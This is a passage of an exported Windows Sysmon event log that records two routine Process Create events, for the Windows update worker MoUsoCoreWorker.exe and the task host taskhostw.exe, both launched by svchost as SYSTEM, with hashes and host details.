+Company: Microsoft Corporation
+OriginalFileName: MoUSOCoreWorker.exe
+CommandLine: ""C:\WINDOWS\uus\AMD64\MoUsoCoreWorker.exe"" useprivatenamespaces
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=406B35B4FCE01CECFBCFB2516061538E,SHA256=8D54A8F23DE560AE12F2446146848B2BACEBE4D7E4535994C1777A82CA37DFF3,IMPHASH=FC4ABD95073526520AF2D8F1C6FCA79B
+ParentProcessGuid: {cc616098-f773-6b19-8e00-000000000300}
+ParentProcessId: 6344
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\WINDOWS\system32\svchost.exe -k netsvcs -p -s UsoSvc
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3792","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:31 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:48:56.105
+ProcessGuid: {cc616098-1318-6b1a-dd04-000000000300}
+ProcessId: 1816
+Image: C:\Windows\System32\taskhostw.exe
+FileVersion: 10.0.26100.7309 (WinBuild.160101.0800)
+Description: Host Process for Windows Tasks
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: taskhostw.exe
+CommandLine: taskhostw.exe
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=7ADEF9365BC735E5337C1BF651D13E8D,SHA256=B8BBDC0B05EE10DD81615C9BD890C5485CB1B6F731C7294C6A1114B473374653,IMPHASH=2196268E7A2880E3ADC74481297D0C4B
+ParentProcessGuid: {cc616098-f6f7-6b19-2400-000000000300}
+ParentProcessId: 1832
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\WINDOWS\system32\svchost.exe -k netsvcs -p -s Schedule
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3791","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:48:56 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
